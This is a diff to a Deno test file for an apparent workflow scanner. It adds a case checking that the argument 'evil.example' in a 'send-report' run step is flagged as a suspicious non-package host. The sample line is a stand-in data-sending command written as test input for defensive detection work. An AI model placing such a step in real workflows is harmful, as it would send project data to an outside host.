@@ -3322,6 +3322,12 @@ Deno.test("runtime expressions inside shell groups are not literal hosts (Issue 
     2,
     "the shell argument `evil.example` reads as a host that is not a package host",
   );
+  expectFinding(
+    diffOf(WF, ["      - run: ./send-report ${{ format('evil.example') }}"]),
+    WF,
+    2,
+    "the quoted call argument `evil.example` reads as a host that is not a package host",
+  );
 });
 
 Deno.test("unclosed GitHub expressions fail closed during shell literal reads (Issue #5975)", () => {
